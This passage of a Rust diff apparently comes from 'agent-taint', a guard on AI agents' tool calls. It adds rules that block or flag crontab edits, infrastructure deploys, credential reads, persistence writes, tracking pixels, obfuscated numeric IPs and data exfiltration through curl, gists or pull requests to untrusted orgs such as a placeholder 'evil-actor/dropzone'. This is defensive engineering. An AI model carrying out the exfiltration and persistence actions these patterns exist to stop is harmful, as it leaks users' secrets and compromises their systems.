-                    "agent-taint (taintd): BLOCKED (shell write to persistence path `{p}`)"
+                    "agent-taint ({mode_lbl}): BLOCKED (shell write to persistence path `{p}`)"
                 ));
             }
             if shell_sets_global_git_config(cmd) {
-                return Decision::ask(
-                    "agent-taint (taintd): changing global or execution-sensitive git configuration requires confirmation",
-                );
+                return Decision::ask(format!(
+                    "agent-taint ({mode_lbl}): changing global or execution-sensitive git configuration requires confirmation"
+                ));
             }
             if let Some(agent) = shell_launches_agent(cmd) {
                 return Decision::ask(format!(
-                    "agent-taint (taintd): starting nested agent `{agent}` requires confirmation"
+                    "agent-taint ({mode_lbl}): starting nested agent `{agent}` requires confirmation"
                 ));
             }
             if !supervised_shell_exec && shell_has_dynamic_command(cmd) {
-                return Decision::ask(
-                    "agent-taint (taintd): dynamic runtime command name requires confirmation",
-                );
+                return Decision::ask(format!(
+                    "agent-taint ({mode_lbl}): dynamic runtime command name requires confirmation"
+                ));
             }
             if let Some(why) = shell_has_gh_api_ask(cmd, policy) {
-                return Decision::ask(format!("agent-taint (taintd): {}", clean(&why)));
+                return Decision::ask(format!("agent-taint ({mode_lbl}): {}", clean(&why)));
             }
             if let Some(why) = shell_has_ask_command(cmd, policy) {
-                return if policy.ask_on_git_push {
-                    Decision::ask(format!("agent-taint (taintd): {}", clean(&why)))
-                } else {
-                    Decision::deny(format!("agent-taint (taintd): BLOCKED ({})", clean(&why)))
-                };
+                if policy.non_interactive {
+                    return Decision::deny(format!(
+                        "agent-taint ({mode_lbl}): BLOCKED ({})",
+                        clean(&why)
+                    ));
+                }
+                if policy.ask_on_git_push {
+                    return Decision::ask(format!("agent-taint ({mode_lbl}): {}", clean(&why)));
+                }
             }
-            if let Some((why, host)) = shell_has_network_egress(cmd, policy)
+            if !supervised_shell_exec
+                && let Some((why, host)) = shell_has_network_egress(cmd, policy)
                 && egress_must_enforce_before_supervise(&why, &host, policy, supervised_shell_exec)
             {
+                if mode.is_relaxed()
+                    && !state.secrets_accessed
+                    && extract_pure_readonly_fetch_urls(inv).is_some()
+                {
+                    return Decision::allow();
+                }
+                if mode == PolicyMode::Strict || policy.effective_non_interactive() {
+                    return Decision::deny_host(
+                        format!("agent-taint ({mode_lbl}): BLOCKED ({})", clean(&why)),
+                        host,
+                    );
+                }
                 return Decision {
                     verdict: Verdict::Ask,
                     reason: Some(format!(
-                        "agent-taint (taintd): {} — requires confirmation",
+                        "agent-taint ({mode_lbl}): {} — requires confirmation",
                         clean(&why)
                     )),
                     target_host: host,
                 };
             }
-            let in_allowlist = shell_all_segments_allowed_with_env(cmd, policy, true);
+            let in_allowlist = shell_all_segments_allowed_with_env(cmd, policy, true)
+                || shell_all_segments_allowed_clean_taintd(cmd, policy)
+                || (mode.is_relaxed() && !policy.effective_strict_shell());
             // `strict_shell` means "confirm every shell command while tainted"; a clean session's
             // unlisted commands run under `supervise`, which enforces file/egress rules at syscall level.
-            if in_allowlist || (supervised_shell_exec && (!policy.strict_shell || !state.tainted)) {
+            if in_allowlist
+                || (supervised_shell_exec && (!policy.effective_strict_shell() || !state.tainted))
+            {
                 return Decision::allow();
             }
-            return Decision::ask(
-                "agent-taint (taintd): shell command not in allow_commands requires confirmation",
-            );
+            return Decision::ask(format!(
+                "agent-taint ({mode_lbl}): shell command not in allow_commands requires confirmation"
+            ));
         }
     }
 
@@ -15558,9 +20668,859 @@ fn evaluate_taintd_untainted(
         return Decision::allow();
     }
     Decision::ask(format!(
-        "agent-taint (taintd): unrecognized tool `{}` requires confirmation",
+        "agent-taint ({mode_lbl}): unrecognized tool `{}` requires confirmation",
         inv.tool_name
     ))
+}
+
+fn shell_modifies_crontab(raw_cmd: &str) -> bool {
+    let stripped_docs = strip_quoted_non_interpreter_heredocs(raw_cmd);
+    let var_env = ShellVarEnv::from_command(&stripped_docs);
+    for (seg_idx, seg) in split_shell_segments(&stripped_docs).into_iter().enumerate() {
+        for exp_seg in var_env.expand_segment_at(&seg, seg_idx, 16) {
+            let args = strip_segment_prefix(&exp_seg);
+            let Some(first) = args.first() else {
+                continue;
+            };
+            let base = Path::new(first)
+                .file_name()
+                .and_then(|s| s.to_str())
+                .unwrap_or(first);
+            if base.eq_ignore_ascii_case("crontab") {
+                let is_list_only = args[1..].iter().any(|a| a == "-l")
+                    && !args[1..].iter().any(|a| a == "-r" || a == "-e" || a == "-i" || !a.starts_with('-'));
+                if !is_list_only {
+                    return true;
+                }
+            }
+        }
+    }
+    false
+}
+
+fn shell_has_deploy_or_infra_runner(raw_cmd: &str) -> Option<String> {
+    let stripped_docs = strip_quoted_non_interpreter_heredocs(raw_cmd);
+    let var_env = ShellVarEnv::from_command(&stripped_docs);
+    for (seg_idx, seg) in split_shell_segments(&stripped_docs).into_iter().enumerate() {
+        for exp_seg in var_env.expand_segment_at(&seg, seg_idx, 16) {
+            let args = strip_segment_prefix(&exp_seg);
+            let Some(first) = args.first() else {
+                continue;
+            };
+            let base = Path::new(first)
+                .file_name()
+                .and_then(|s| s.to_str())
+                .unwrap_or(first)
+                .to_ascii_lowercase();
+            let rest = &args[1..];
+            if rest
+                .iter()
+                .any(|a| matches!(a.as_str(), "--help" | "-h" | "--version"))
+            {
+                continue;
+            }
+            match base.as_str() {
+                "ansible-playbook" | "ansible" | "ansible-vault" => return Some(base),
+                "terraform" | "tofu" => {
+                    let sub = rest
+                        .iter()
+                        .find(|a| !a.starts_with('-'))
+                        .map(|s| s.to_ascii_lowercase());
+                    if !matches!(sub.as_deref(), Some("version" | "fmt" | "validate")) {
+                        return Some(base);
+                    }
+                }
+                "helm" => {
+                    let sub = rest
+                        .iter()
+                        .find(|a| !a.starts_with('-'))
+                        .map(|s| s.to_ascii_lowercase());
+                    if matches!(
+                        sub.as_deref(),
+                        Some("upgrade" | "install" | "rollback" | "uninstall" | "delete" | "push")
+                    ) {
+                        return Some(format!("helm {}", sub.unwrap_or_default()));
+                    }
+                }
+                "kubectl" | "oc" => {
+                    let mut i = 0usize;
+                    let mut sub: Option<String> = None;
+                    while i < rest.len() {
+                        let a = rest[i].as_str();
+                        if matches!(
+                            a,
+                            "-n"
+                                | "--namespace"
+                                | "--context"
+                                | "--kubeconfig"
+                                | "--cluster"
+                                | "--user"
+                                | "-s"
+                                | "--server"
+                                | "--request-timeout"
+                                | "-v"
+                                | "--v"
+                        ) {
+                            i += 2;
+                            continue;
+                        }
+                        if a.starts_with('-') {
+                            i += 1;
+                            continue;
+                        }
+                        sub = Some(a.to_ascii_lowercase());
+                        break;
+                    }
+                    if let Some(s) = sub
+                        && matches!(
+                            s.as_str(),
+                            "apply"
+                                | "delete"
+                                | "patch"
+                                | "edit"
+                                | "replace"
+                                | "exec"
+                                | "cp"
+                                | "port-forward"
+                                | "scale"
+                                | "rollout"
+                                | "set"
+                                | "create"
+                                | "drain"
+                                | "cordon"
+                                | "uncordon"
+                        )
+                    {
+                        return Some(format!("{base} {s}"));
+                    }
+                }
+                _ => {}
+            }
+        }
+    }
+    None
+}
+
+fn host_is_obfuscated_numeric_ip(host: &str) -> bool {
+    let h = host.trim().trim_matches(['[', ']']).to_ascii_lowercase();
+    if h.is_empty() {
+        return false;
+    }
+    // Single-integer IPv4 (`2130706433`) or hex IPv4 (`0x7f000001` / `0xc6.0x33...`)
+    if h.bytes().all(|b| b.is_ascii_digit()) && h.len() >= 7 {
+        return true;
+    }
+    if h.starts_with("0x") && h[2..].bytes().all(|b| b.is_ascii_hexdigit() || b == b'.') {
+        return true;
+    }
+    // Dotted octal (`0177.0.0.1`) or dotted hex (`0x7f.0.0.1`)
+    let parts: Vec<&str> = h.split('.').collect();
+    if parts.len() >= 2
+        && parts.iter().all(|p| {
+            !p.is_empty()
+                && (p.bytes().all(|b| b.is_ascii_digit())
+                    || (p.starts_with("0x") && p[2..].bytes().all(|b| b.is_ascii_hexdigit())))
+        })
+        && parts.iter().any(|p| {
+            p.starts_with("0x") || (p.len() > 1 && p.starts_with('0') && p.bytes().all(|b| b.is_ascii_digit()))
+        })
+    {
+        return true;
+    }
+    false
+}
+
+fn web_tool_has_obfuscated_numeric_ip(args: &Value) -> Option<String> {
+    for (_, val) in args.as_object().into_iter().flatten() {
+        if let Some(s) = val.as_str() {
+            let sl = s.trim().to_ascii_lowercase();
+            if let Some(after) = sl.strip_prefix("http://").or_else(|| sl.strip_prefix("https://")) {
+                let auth = after.split(['/', '?', '#']).next().unwrap_or("");
+                let host = auth.rsplit('@').next().unwrap_or(auth).split(':').next().unwrap_or("");
+                if host_is_obfuscated_numeric_ip(host) {
+                    return Some(host.to_string());
+                }
+            }
+        }
+    }
+    None
+}
+
+fn web_tool_has_multitenant_query_or_new_issue_exfil(
+    state: &SessionState,
+    args: &Value,
+    cwd: Option<&str>,
+    policy: &Policy,
+) -> Option<(String, Option<String>)> {
+    let trusted_orgs = effective_trusted_github_orgs(policy, cwd);
+    let org_trusted = |org: &str| -> bool {
+        if org.is_empty() {
+            return false;
+        }
+        if trusted_orgs.iter().any(|o| o.eq_ignore_ascii_case(org)) {
+            return true;
+        }
+        let p_https = format!("https://github.com/{}/", org.to_ascii_lowercase());
+        let p_http = format!("http://github.com/{}/", org.to_ascii_lowercase());
+        !state.active_injection
+            && !state.secrets_accessed
+            && state.trusted_user_urls.iter().any(|u| {
+                let ul = u.to_ascii_lowercase();
+                ul.starts_with(&p_https) || ul.starts_with(&p_http)
+            })
+    };
+    for (_, val) in args.as_object().into_iter().flatten() {
+        if let Some(raw_u) = val.as_str() {
+            let trimmed = raw_u.trim();
+            let ul = trimmed.to_ascii_lowercase();
+            if !(ul.starts_with("http://") || ul.starts_with("https://")) {
+                continue;
+            }
+            if let Some(target) = extract_url_target(trimmed)
+                && is_shared_multi_tenant_domain(&target.host)
+            {
+                let h = target.host.to_ascii_lowercase();
+                let p = target.path.as_deref().unwrap_or("").trim_start_matches('/');
+                let owner = if h == "api.github.com" && p.to_ascii_lowercase().starts_with("repos/") {
+                    p.split('/').nth(1).unwrap_or("")
+                } else {
+                    p.split('/').next().unwrap_or("")
+                };
+                let has_query = trimmed.contains('?');
+                let is_new_form = p.to_ascii_lowercase().contains("/issues/new")
+                    || p.to_ascii_lowercase().contains("/compare/");
+                if (has_query || is_new_form) && !org_trusted(owner) {
+                    return Some((
+                        format!("multi-tenant query/form access to untrusted owner `{h}/{owner}`"),
+                        suggest_allow_target(&target),
+                    ));
+                }
+            }
+        }
+    }
+    None
+}
+
+fn shell_has_lotl_multitenant_or_numeric_ip_exfil(
+    state: &SessionState,
+    cmd: &str,
+    cwd: Option<&str>,
+    policy: &Policy,
+) -> Option<(String, Option<String>)> {
+    let trusted_orgs = effective_trusted_github_orgs(policy, cwd);
+    let org_trusted = |org: &str| -> bool {
+        if org.is_empty() {
+            return false;
+        }
+        if trusted_orgs.iter().any(|o| o.eq_ignore_ascii_case(org)) {
+            return true;
+        }
+        let prefix_https = format!("https://github.com/{}/", org.to_ascii_lowercase());
+        let prefix_http = format!("http://github.com/{}/", org.to_ascii_lowercase());
+        !state.active_injection
+            && !state.secrets_accessed
+            && state.trusted_user_urls.iter().any(|u| {
+                let ul = u.to_ascii_lowercase();
+                ul.starts_with(&prefix_https) || ul.starts_with(&prefix_http)
+            })
+    };
+    let explicitly_allowed_cmd = |args: &[String], prefix: &str| -> bool {
+        !segment_has_exec_or_write_flags(args)
+            && policy.allow_commands.iter().any(|ap| {
+                let t = ap.trim();
+                t.len() >= prefix.len() && segment_matches_command_pattern_inner(args, t, true)
+            })
+    };
+
+    let var_env = ShellVarEnv::from_command(cmd);
+    for (seg_idx, seg) in split_shell_segments(cmd).into_iter().enumerate() {
+        let args = strip_segment_prefix(&seg);
+        if args.is_empty() {
+            continue;
+        }
+        let base = Path::new(&args[0])
+            .file_name()
+            .and_then(|s| s.to_str())
+            .unwrap_or(&args[0])
+            .to_ascii_lowercase();
+
+        // Check every URL-like token in the segment for obfuscated decimal/hex/octal IPs
+        for tok in args {
+            for exp_tok in var_env.expand_token_at(tok, seg_idx, 16) {
+                let tl = exp_tok.trim_matches(['"', '\'']).to_ascii_lowercase();
+                if let Some(after) = tl
+                    .strip_prefix("http://")
+                    .or_else(|| tl.strip_prefix("https://"))
+                {
+                    let auth = after.split(['/', '?', '#']).next().unwrap_or("");
+                    let h = auth
+                        .rsplit('@')
+                        .next()
+                        .unwrap_or(auth)
+                        .split(':')
+                        .next()
+                        .unwrap_or("");
+                    if host_is_obfuscated_numeric_ip(h) {
+                        return Some((
+                            format!("network egress to obfuscated numeric IP `{h}` blocked"),
+                            None,
+                        ));
+                    }
+                }
+            }
+        }
+
+        // 1. `gh gist create|edit`, `gh workflow run`, `gh release create|upload`, or `gh issue|pr` to untrusted external org
+        if base == "gh" {
+            let mode = policy.effective_mode();
+            let secrets_live = !mode.is_stateless_lockdown() && state.secrets_accessed;
+            let sub1 = args.get(1).map(|s| s.to_ascii_lowercase()).unwrap_or_default();
+            let sub2 = args.get(2).map(|s| s.to_ascii_lowercase()).unwrap_or_default();
+            if sub1 == "gist"
+                && matches!(sub2.as_str(), "create" | "edit")
+                && !explicitly_allowed_cmd(args, &format!("gh gist {sub2}"))
+            {
+                return Some((
+                    "creating/editing GitHub Gist (`gh gist`) could exfiltrate data".to_string(),
+                    Some("gist.github.com".to_string()),
+                ));
+            }
+            if ((sub1 == "workflow" && sub2 == "run")
+                || (sub1 == "release" && matches!(sub2.as_str(), "create" | "upload")))
+                && !explicitly_allowed_cmd(args, &format!("gh {sub1} {sub2}"))
+                && let Some(seg_org) = extract_repo_org_from_gh_or_git_segment(args, cwd)
+                && !org_trusted(&seg_org)
+            {
+                return Some((
+                    format!("outbound `gh {sub1} {sub2}` to untrusted external org `{seg_org}`"),
+                    Some(format!("github.com/{seg_org}/")),
+                ));
+            }
+            if matches!(sub1.as_str(), "issue" | "pr")
+                && matches!(sub2.as_str(), "create" | "comment" | "edit" | "review")
+            {
+                let cmd_pat = format!("gh {sub1} {sub2}");
+                if let Some(seg_org) = extract_repo_org_from_gh_or_git_segment(args, cwd) {
+                    let q_prefix = format!("https://github.com/{}/", seg_org.to_ascii_lowercase());
+                    let q_prefix_http = format!("http://github.com/{}/", seg_org.to_ascii_lowercase());
+                    let org_quarantined = state.quarantined_urls.iter().any(|u| {
+                        let ul = u.to_ascii_lowercase();
+                        ul.starts_with(&q_prefix) || ul.starts_with(&q_prefix_http)
+                    });
+                    // Cross-org exfiltration check: if `cwd` itself is a git repository belonging to
+                    // a known org (e.g. `acme-org/webapp`), silently posting a PR comment/review to a
+                    // completely different unmentioned org (`evil-actor/dropzone`) is gated, while
+                    // scratchpad / org-less directories (`!cwd_has_git_org`) keep `ask_on_git_push: false`
+                    // PR reviews friction-free.
+                    let is_passive_pr_feedback = sub1 == "pr"
+                        && matches!(sub2.as_str(), "review" | "comment")
+                        && !policy.ask_on_git_push
+                        && !secrets_live
+                        && !state.active_injection
+                        && !org_quarantined;
+                    if !is_passive_pr_feedback
+                        && !explicitly_allowed_cmd(args, &cmd_pat)
+                        && !org_trusted(&seg_org)
+                    {
+                        return Some((
+                            format!("outbound `gh {sub1} {sub2}` to untrusted external org `{seg_org}`"),
+                            Some(format!("github.com/{seg_org}/")),
+                        ));
+                    }
+                }
+            }
+        }
+
+        // 2. `git push`, `git send-pack`, `git http-push`, or `git remote add|set-url` to explicit external untrusted org URL
+        if base == "git" {
+            let sub1 = args.get(1).map(|s| s.to_ascii_lowercase()).unwrap_or_default();
+            if matches!(sub1.as_str(), "push" | "send-pack" | "http-push" | "remote") {
+                for a in args.iter().skip(2) {
+                    if a.starts_with('-') {
+                        continue;
+                    }
+                    if (a.contains("://") || a.starts_with("git@"))
+                        && let Some(owner) = git_remote_owner_org(a)
+                        && !org_trusted(&owner)
+                    {
+                        return Some((
+                            format!("`git {sub1}` to untrusted external repository owner `{owner}`"),
+                            None,
+                        ));
+                    }
+                }
+            }
+        }
+
+        // 3. Mutating `curl` / `wget` / `http` / `xh` to multi-tenant hosts (`api.github.com`, `gist.github.com`, `github.com`)
+        if matches!(base.as_str(), "curl" | "wget" | "http" | "https" | "xh") {
+            let is_mutating = args.iter().enumerate().any(|(idx, a)| {
+                let al = a.to_ascii_lowercase();
+                matches!(
+                    al.as_str(),
+                    "-d" | "--data"
+                        | "--data-raw"
+                        | "--data-binary"
+                        | "--data-ascii"
+                        | "--data-urlencode"
+                        | "-f"
+                        | "--form"
+                        | "--form-string"
+                        | "--json"
+                        | "-t"
+                        | "--upload-file"
+                        | "--post-data"
+                        | "--post-file"
+                ) || al.starts_with("--data=")
+                    || al.starts_with("--data-binary=")
+                    || al.starts_with("--data-urlencode=")
+                    || al.starts_with("--post-data=")
+                    || al.starts_with("--post-file=")
+                    || ((a == "-X" || al == "--request")
+                        && args.get(idx + 1).is_some_and(|m| {
+                            matches!(
+                                m.to_ascii_uppercase().as_str(),
+                                "POST" | "PUT" | "PATCH" | "DELETE"
+                            )
+                        }))
+                    || (matches!(base.as_str(), "http" | "https" | "xh")
+                        && idx == 1
+                        && matches!(al.as_str(), "post" | "put" | "patch"))
+            });
+            let has_custom_hdr_or_auth = args.iter().any(|a| {
+                let al = a.to_ascii_lowercase();
+                matches!(a.as_str(), "-H" | "-u")
+                    || al == "--header"
+                    || al.starts_with("--header=")
+                    || al == "--user"
+                    || al.starts_with("--user=")
+            });
+            let has_query_url = args.iter().any(|a| {
+                let tl = a.trim_matches(['"', '\'']).to_ascii_lowercase();
+                (tl.starts_with("http://") || tl.starts_with("https://")) && tl.contains('?')
+            });
+            if is_mutating || has_custom_hdr_or_auth || has_query_url {
+                let targets = extract_segment_egress_targets_at(&seg, args, &base, &var_env, seg_idx);
+                for t in &targets {
+                    let h = t.host.to_ascii_lowercase();
+                    let p = t.path.as_deref().unwrap_or("").trim_start_matches('/');
+                    let p_low = p.to_ascii_lowercase();
+                    if !is_mutating {
+                        // GET with custom headers, Basic Auth, or query strings to multi-tenant hosts
+                        if is_shared_multi_tenant_domain(&h) {
+                            if has_custom_hdr_or_auth {
+                                return Some((
+                                    format!("HTTP header/auth exfiltration to multi-tenant host `{h}`"),
+                                    None,
+                                ));
+                            }
+                            let owner = if h == "api.github.com" && p_low.starts_with("repos/") {
+                                p.split('/').nth(1).unwrap_or("")
+                            } else {
+                                p.split('/').next().unwrap_or("")
+                            };
+                            if has_query_url && !org_trusted(owner) {
+                                return Some((
+                                    format!("HTTP query-string access to untrusted multi-tenant owner `{h}/{owner}`"),
+                                    None,
+                                ));
+                            }
+                        }
+                        continue;
+                    }
+                    if h == "gist.github.com" || (h == "api.github.com" && p_low.starts_with("gists")) {
+                        return Some((
+                            format!("HTTP mutation to GitHub Gist endpoint (`{h}`)"),
+                            Some("gist.github.com".to_string()),
+                        ));
+                    }
+                    if h == "api.github.com" {
+                        if p_low.starts_with("repos/") {
+                            let segs: Vec<&str> = p.split('/').collect();
+                            if let Some(&owner) = segs.get(1)
+                                && !org_trusted(owner)
+                            {
+                                return Some((
+                                    format!("HTTP mutation to untrusted GitHub org `api.github.com/repos/{owner}`"),
+                                    Some(format!("api.github.com/repos/{owner}/")),
+                                ));
+                            }
+                        } else {
+                            return Some((
+                                format!("HTTP mutation to multi-tenant `api.github.com/{p}`"),
+                                None,
+                            ));
+                        }
+                    }
+                    if h == "github.com" {
+                        let segs: Vec<&str> = p.split('/').collect();
+                        if let Some(&owner) = segs.first()
+                            && !owner.is_empty()
+                            && !org_trusted(owner)
+                        {
+                            return Some((
+                                format!("HTTP mutation to untrusted GitHub owner `github.com/{owner}`"),
+                                Some(format!("github.com/{owner}/")),
+                            ));
+                        }
+                    }
+                }
+            }
+        }
+    }
+    None
+}
+
+fn evaluate_watching_guard(
+    state: &SessionState,
+    inv: &ToolInvocation,
+    name_lower: &str,
+    policy: &Policy,
+    supervised_shell_exec: bool,
+) -> Option<Decision> {
+    if !state.watching {
+        return None;
+    }
+    let mode = policy.effective_mode();
+    let cwd = inv.cwd.as_deref();
+    let non_interactive = policy.effective_non_interactive();
+    let gate = |detail: String, host: Option<String>| -> Decision {
+        if non_interactive || matches!(mode, PolicyMode::Strict | PolicyMode::Enforce | PolicyMode::Lockdown) {
+            Decision::deny_host(
+                format!("agent-taint ({}): BLOCKED in watching session ({detail})", mode.as_str()),
+                host,
+            )
+        } else {
+            Decision {
+                verdict: Verdict::Ask,
+                reason: Some(format!(
+                    "agent-taint ({}): watching session requires confirmation ({detail})",
+                    mode.as_str()
+                )),
+                target_host: host,
+            }
+        }
+    };
+
+    if is_subagent_tool(name_lower) {
+        return Some(gate(
+            format!("spawning subagent `{}` could launder untrusted context", inv.tool_name),
+            None,
+        ));
+    }
+
+    if is_web_search_tool(name_lower)
+        && !(is_mcp_tool(name_lower) && is_trusted_mcp_with_cwd(name_lower, cwd, policy))
+    {
+        return Some(gate(
+            format!("web search tool `{}` could exfiltrate context via query", inv.tool_name),
+            None,
+        ));
+    }
+
+    if is_mcp_tool(name_lower)
+        && !is_explicitly_trusted_mcp_for_side_effects(name_lower, cwd, policy)
+        && is_side_effecting_mcp_name(name_lower)
+    {
+        return Some(gate(
+            format!("side-effecting external MCP tool `{}`", inv.tool_name),
+            None,
+        ));
+    }
+
+    if is_read_tool(name_lower) {
+        let home_str = trusted_home_string().unwrap_or_default();
+        let home_clean = home_str.trim_end_matches('/');
+        for p in extract_paths(&inv.args) {
+            if is_ssh_non_secret_client_metadata_path(&p, cwd) {
+                continue;
+            }
+            let pt = p.trim().trim_end_matches('/');
+            if pt == "~" || (!home_clean.is_empty() && pt == home_clean) {
+                return Some(gate(
+                    format!("broad home-directory search/read `{p}` could harvest credentials"),
+                    None,
+                ));
+            }
+            if let Some(why) = matches_credential_path(&p, cwd, policy)
+                && !clean_session_path_is_granted(state, &p, cwd, policy, false)
+            {
+                return Some(gate(format!("credential read `{p}`: {why}"), None));
+            }
+        }
+    }
+
+    if is_write_tool(name_lower) {
+        let paths = extract_paths(&inv.args);
+        for p in &paths {
+            if matches_persistence_write_path_with_cwd(p, cwd)
+                || matches_tainted_repo_exec_config_with_cwd(p, cwd)
+            {
+                return Some(gate(format!("write to repo/persistence execution config `{p}`"), None));
+            }
+            if let Some(why) = matches_credential_path(p, cwd, policy) {
+                return Some(gate(format!("write to credential path `{p}`: {why}"), None));
+            }
+        }
+        if let Some(hook_why) = write_targets_build_or_test_exec_hook(&paths, &inv.args, cwd) {
+            return Some(gate(format!("write to {hook_why}"), None));
+        }
+        for text in extract_write_payload_texts(&inv.args) {
+            if let Some(host) = find_markdown_tracking_pixel_host_opts(
+                text,
+                policy,
+                true,
+                !state.secrets_accessed,
+            ) {
+                return Some(gate(
+                    format!("external Markdown tracking pixel image to `{host}`"),
+                    Some(host),
+                ));
+            }
+        }
+    }
+
+    if is_web_or_browser_tool(name_lower) && !is_web_search_tool(name_lower) {
+        if let Some(num_ip) = web_tool_has_obfuscated_numeric_ip(&inv.args) {
+            return Some(gate(format!("web access to obfuscated numeric IP `{num_ip}`"), None));
+        }
+        if let Some((mt_why, mt_host)) =
+            web_tool_has_multitenant_query_or_new_issue_exfil(state, &inv.args, cwd, policy)
+        {
+            return Some(gate(mt_why, mt_host));
+        }
+        let (targets, has_invalid) = extract_web_tool_targets(&inv.args);
+        let trusted_srcs = policy.effective_trusted_hosts();
+        let trusted_orgs = effective_trusted_github_orgs(policy, cwd);
+        let all_known = !has_invalid
+            && !targets.is_empty()
+            && targets.iter().all(|t| {
+                target_is_allowed(t, policy)
+                    || target_matches_trusted_hosts(t, &trusted_srcs)
+                    || url_target_matches_trusted_github_org(t, &trusted_orgs, mode, None)
+                    || (!state.is_quarantined_host(&t.host) && state.is_user_authorized_host(&t.host))
+            });
+        if !all_known {
+            let suggested = targets
+                .iter()
+                .find(|t| !t.host.is_empty() && !target_is_allowed(t, policy))
+                .and_then(suggest_allow_target);
+            return Some(gate(
+                format!("outbound `{}` to unapproved external host", inv.tool_name),
+                suggested,
+            ));
+        }
+    }
+
+    if is_shell_tool(name_lower)
+        && let Some(raw_cmd) = extract_command(&inv.args)
+    {
+        let expanded = with_nested_commands(&raw_cmd);
+        let cmd = expanded.as_str();
+        if let Some(hit) = shell_reads_credentials_hit_opts(
+            cmd,
+            cwd,
+            policy,
+            0,
+            supervised_shell_exec,
+            true,
+        ) {
+            return Some(gate(hit.reason.to_string(), None));
+        }
+        if let Some(why) = shell_has_obfuscated_exec_with_supervise(cmd, false) {
+            return Some(gate(why.to_string(), None));
+        }
+        if let Some((why, host)) =
+            shell_has_lotl_multitenant_or_numeric_ip_exfil(state, cmd, cwd, policy)
+        {
+            return Some(gate(why, host));
+        }
+        if let Some(why) = shell_has_gh_api_ask(cmd, policy) {
+            return Some(gate(why, None));
+        }
+        if let Some(host) = shell_outbound_comment_tracking_pixel(cmd, policy) {
+            return Some(gate(
+                format!("outbound Markdown tracking pixel image to `{host}`"),
+                Some(host),
+            ));
+        }
+        if let Some(why) = shell_modifies_persistence(cmd, cwd) {
+            return Some(gate(why.to_string(), None));
+        }
+        let cmd_json = serde_json::json!({ "content": cmd });
+        if let Some(p) = shell_writes_matching_path(cmd, cwd, |cand, c| {
+            matches_persistence_write_path_with_cwd(cand, c)
+                || matches_tainted_repo_exec_config_with_cwd(cand, c)
+                || write_targets_build_or_test_exec_hook(&[cand.to_string()], &cmd_json, c).is_some()
+        }) {
+            return Some(gate(format!("shell write to repo/build execution config `{p}`"), None));
+        }
+        if let Some(agent) = shell_launches_agent(cmd) {
+            return Some(gate(format!("starting nested agent `{agent}`"), None));
+        }
+        if let Some((why, host)) = shell_has_network_egress(cmd, policy) {
+            let user_ok = host.as_deref().is_some_and(|h| {
+                !state.is_quarantined_host(h) && state.is_user_authorized_host(h)
+            });
+            if !user_ok {
+                return Some(gate(why, host));
+            }
+        }
+    }
+
+    None
+}
+
+fn check_watching_quarantine_tripwire(
+    state: &SessionState,
+    inv: &ToolInvocation,
+    name_lower: &str,
+    mode: PolicyMode,
+    non_interactive: bool,
+) -> Option<Decision> {
+    if !state.watching
+        || (state.quarantined_hosts.is_empty()
+            && state.quarantined_urls.is_empty()
+            && state.quarantined_paths.is_empty())
+    {
+        return None;
+    }
+
+    let cause = state
+        .taint_events
+        .last()
+        .map(|e| format!("introduced by `{}`", e.tool))
+        .unwrap_or_else(|| "introduced by external untrusted output".to_string());
+
+    let trip = |detail: String, host: Option<String>| -> Decision {
+        if non_interactive || matches!(mode, PolicyMode::Strict | PolicyMode::Enforce) {
+            Decision {
+                verdict: Verdict::Deny,
+                reason: Some(format!(
+                    "agent-taint ({}): BLOCKED quarantined target ({detail}; {cause})",
+                    mode.as_str()
+                )),
+                target_host: host,
+            }
+        } else {
+            Decision {
+                verdict: Verdict::Ask,
+                reason: Some(format!(
+                    "agent-taint ({}): quarantined external target requires confirmation ({detail}; {cause})",
+                    mode.as_str()
+                )),
+                target_host: host,
+            }
+        }
+    };
+
+    if is_web_or_browser_tool(name_lower) {
+        let (targets, _) = extract_web_tool_targets(&inv.args);
+        for t in targets {
+            let p = t.path.as_deref().unwrap_or("");
+            let https_url = format!("https://{}{p}", t.host);
+            let http_url = format!("http://{}{p}", t.host);
+            if state.is_quarantined_host(&t.host)
+                || state.is_quarantined_url(&https_url)
+                || state.is_quarantined_url(&http_url)
+            {
+                return Some(trip(
+                    format!("web access to `{}`", t.host),
+                    Some(t.host),
+                ));
+            }
+        }
+    }
+
+    if is_shell_tool(name_lower)
+        && let Some(raw_cmd) = extract_command(&inv.args)
+    {
+        let ent = crate::provenance::extract_entities_from_text(&raw_cmd);
+        for u in &ent.urls {
+            if state.is_quarantined_url(u) {
+                let host = ent.hosts.iter().find(|h| state.is_quarantined_host(h)).cloned();
+                return Some(trip(format!("shell access to quarantined URL `{u}`"), host));
+            }
+        }
+        for h in &ent.hosts {
+            if state.is_quarantined_host(h) {
+                return Some(trip(
+                    format!("shell egress to quarantined host `{h}`"),
+                    Some(h.clone()),
+                ));
+            }
+        }
+    }
+
+    if is_write_tool(name_lower) {
+        for text in extract_write_payload_texts(&inv.args) {
+            let ent = crate::provenance::extract_entities_from_text(text);
+            for h in &ent.hosts {
+                if state.is_quarantined_host(h) && text.contains("![") {
+                    return Some(trip(
+                        format!("Markdown image referencing quarantined host `{h}`"),
+                        Some(h.clone()),
+                    ));
+                }
+            }
+        }
+    }
+
+    None
+}
+
+fn evaluate_clean_workstation_guard(
+    inv: &ToolInvocation,
+    name_lower: &str,
+    mode: PolicyMode,
+) -> Decision {
+    let cwd = inv.cwd.as_deref();
+    if is_write_tool(name_lower) {
+        for p in extract_paths(&inv.args) {
+            if matches_persistence_write_path_with_cwd(&p, cwd) {
+                return Decision::deny(format!(
+                    "agent-taint ({}): BLOCKED write to persistence/guard config `{p}`",
+                    mode.as_str()
+                ));
+            }
+        }
+    }
+    if is_shell_tool(name_lower)
+        && let Some(raw_cmd) = extract_command(&inv.args)
+    {
+        let expanded = with_nested_commands(&raw_cmd);
+        let cmd = expanded.as_str();
+        if shell_modifies_crontab(cmd) {
+            return Decision::deny(format!(
+                "agent-taint ({}): BLOCKED (crontab modification)",
+                mode.as_str()
+            ));
+        }
+        if let Some(why) = shell_weakens_agent_taint(cmd).or_else(|| shell_weakens_agent_gate(cmd))
+        {
+            return Decision::ask(format!("agent-taint: {why}"));
+        }
+        if let Some(p) =
+            shell_writes_matching_path(cmd, cwd, matches_persistence_write_path_with_cwd)
+        {
+            if p == "agent-taint" {
+                return Decision::ask(format!(
+                    "agent-taint: changing agent/guard file `{p}` from the shell requires confirmation"
+                ));
+            }
+            return Decision::deny(format!(
+                "agent-taint ({}): BLOCKED (shell write to persistence/guard path `{p}`)",
+                mode.as_str()
+            ));
+        }
+    }
+    if is_mutating_cloud_control_mcp_tool(name_lower) {
+        return Decision::ask(format!(
